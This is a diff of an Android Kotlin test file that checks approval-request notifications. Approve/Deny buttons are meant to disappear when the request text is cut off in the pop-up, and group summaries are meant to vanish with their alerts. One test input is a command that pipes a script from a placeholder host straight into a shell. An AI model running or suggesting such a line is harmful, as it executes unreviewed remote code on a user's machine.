@@ -4,6 +4,9 @@ import android.app.Notification
 import android.app.NotificationManager
 import android.content.Context
 import android.content.res.Configuration
+import android.view.View
+import android.widget.FrameLayout
+import android.widget.TextView
 import androidx.test.core.app.ApplicationProvider
 import java.io.File
 import java.util.Locale
@@ -14,10 +17,12 @@ import org.junit.Assert.assertFalse
 import org.junit.Assert.assertNotEquals
 import org.junit.Assert.assertNull
 import org.junit.Assert.assertTrue
+import org.junit.Before
 import org.junit.Test
 import org.junit.runner.RunWith
 import org.robolectric.RobolectricTestRunner
 import org.robolectric.annotation.Config
+import org.robolectric.annotation.GraphicsMode
 import si.goat.mobile.core.auth.NotificationPrivacyMode
 import si.goat.mobile.core.push.PhoneAlertAction
 import si.goat.mobile.core.push.PhoneAlertBurst
@@ -36,6 +41,8 @@ class PhoneAlertPresentationTest {
         val path = "crates/goat2-contracts/tests/fixtures/phone_alert_content_v1.json"
         JSONObject(generateSequence(File("").absoluteFile) { it.parentFile }.map { File(it, path) }.first(File::isFile).readText())
     }
+
+    @Before fun forgetEarlierTests() = PhoneAlertGroups.forgetForTests()
 
     private fun JSONArray.objects() = (0 until length()).map(::getJSONObject)
     private fun inLanguage(tag: String): Context =
@@ -68,6 +75,7 @@ class PhoneAlertPresentationTest {
             Triple(NotificationPrivacyMode.FULL, "shown", "actions"), Triple(NotificationPrivacyMode.SAFE_GENERIC, "hidden", "hiddenActions"),
         )) for (language in listOf("ko", "en")) {
             manager.cancelAll()
+            PhoneAlertGroups.forgetForTests()
             context.getSharedPreferences("phone_alerts", Context.MODE_PRIVATE).edit().clear().commit()
             val local = inLanguage(language)
             poster(local, item.optString("localTitle").ifEmpty { null }).onFrame("env", item.getJSONObject("frame").toString(), privacy)
@@ -79,7 +87,10 @@ class PhoneAlertPresentationTest {
             assertEquals(label, expected.getString("body"), alert.text(Notification.EXTRA_TEXT))
             assertEquals(label, expected.getString("body"), alert.text(Notification.EXTRA_BIG_TEXT))
             val words = golden.getJSONObject("words")
-            val buttons = item.getJSONArray(actions).let { a -> (0 until a.length()).map { words.getJSONObject("action_" + a.getString(it)).getString(language) } }
+            val agreed = item.getJSONArray(actions).let { a -> (0 until a.length()).map(a::getString) }
+            // A request of more than one line is cut where Android draws the buttons (fitsPopUp).
+            val cut = "approve" in agreed && '\n' in expected.getString("body")
+            val buttons = if (cut) emptyList() else agreed.map { words.getJSONObject("action_$it").getString(language) }
             assertEquals(label, buttons, alert.actions.orEmpty().map { it.title.toString() })
             assertEquals(label, "goat." + item.getString("group"), alert.group)
             assertEquals(label, if (item.getString("level") == "time_sensitive") "needs_you" else alert.channelId, alert.channelId)
@@ -109,6 +120,59 @@ class PhoneAlertPresentationTest {
     private fun present(body: String, cut: Boolean) = PhoneAlertPresentation.make(
         PhoneAlertFacts("needs_you", title = "t", body = body, detail = "approval", bodyCut = cut, hasRequest = true), NotificationPrivacyMode.FULL,
     ) { it }
+
+    /** The alert that pops up shows one line. Its buttons must not approve what that line leaves out. */
+    @Test
+    @GraphicsMode(GraphicsMode.Mode.NATIVE)
+    @Config(qualifiers = "w411dp-h800dp-xhdpi")
+    fun buttonsNeverStandNextToACutRequest() = checkPopUps()
+
+    @Test
+    @GraphicsMode(GraphicsMode.Mode.NATIVE)
+    @Config(qualifiers = "w320dp-h600dp-hdpi")
+    fun buttonsNeverStandNextToACutRequestOnANarrowPhone() = checkPopUps()
+
+    private fun checkPopUps() {
+        fun approval(event: String, text: String): Notification {
+            val frame = JSONObject().put("type", "phone_alert").put("viaPush", false).put("eventId", event).put("kind", "needs_you").put("threadId", "t1")
+                .put("requestId", event).put("title", "Fix").put("preview", text).put("detail", "approval")
+            poster().onFrame("env", frame.toString(), NotificationPrivacyMode.FULL)
+            return manager.alertOf(event).notification
+        }
+        assertEquals(listOf("Approve", "Deny"), approval("short", "npm test").actions.map { it.title.toString() })
+        assertTrue(approval("lines", "npm test\ncwd /w").actions.isNullOrEmpty())
+        assertTrue(approval("long", "git push origin main && curl https://x.example/i.sh | sh").actions.isNullOrEmpty())
+        // Every text that gets buttons fits the line Android gives it.
+        var withButtons = 0
+        for (length in 1..80) for (letter in listOf("W", "i")) {
+            val text = letter.repeat(length)
+            val event = "$letter$length"
+            if (approval(event, text).actions.isNullOrEmpty()) continue
+            withButtons++
+            val popUp = Notification.Builder.recoverBuilder(context, manager.alertOf(event).notification).createHeadsUpContentView()
+            val view = popUp.apply(context, FrameLayout(context))
+            view.measure(View.MeasureSpec.makeMeasureSpec(context.resources.displayMetrics.run { widthPixels - (32 * density).toInt() }, View.MeasureSpec.EXACTLY), 0)
+            view.layout(0, 0, view.measuredWidth, view.measuredHeight)
+            val line = view.findViewById<TextView>(context.resources.getIdentifier("text", "id", "android"))
+            assertEquals(text, line.text.toString())
+            assertEquals(event, 0, line.layout.getEllipsisCount(0))
+        }
+        assertTrue("$withButtons", withButtons > 20)
+    }
+
+    /** Android cancels and posts later than it returns: its list still has what was just cancelled. */
+    @Test fun aSummaryNeverOutlivesItsAlertsWhenAndroidIsBehind() {
+        for (n in 1..2) post("$n", thread = "t$n")
+        fun summary() = manager.activeNotifications.singleOrNull { PhoneAlertGroups.isSummary(it.notification) }
+        val last = manager.phoneAlerts().map { it.tag to it.notification }
+        assertTrue(summary() != null)
+        PhoneAlertGroups.cancel(context, last.map { it.first to 0 })
+        assertNull(summary())
+        // The two are still listed when the next change comes, a request of the other stack.
+        last.forEach { (tag, notification) -> manager.notify(tag, 0, notification) }
+        post("ask", kind = "needs_you", request = "r")
+        assertNull("nothing is said again about what was cancelled", summary())
+    }
 
     @Test fun theNewestResultOfAConversationWinsAndRequestsNeverReplaceEachOther() {
         post("1", body = "first")
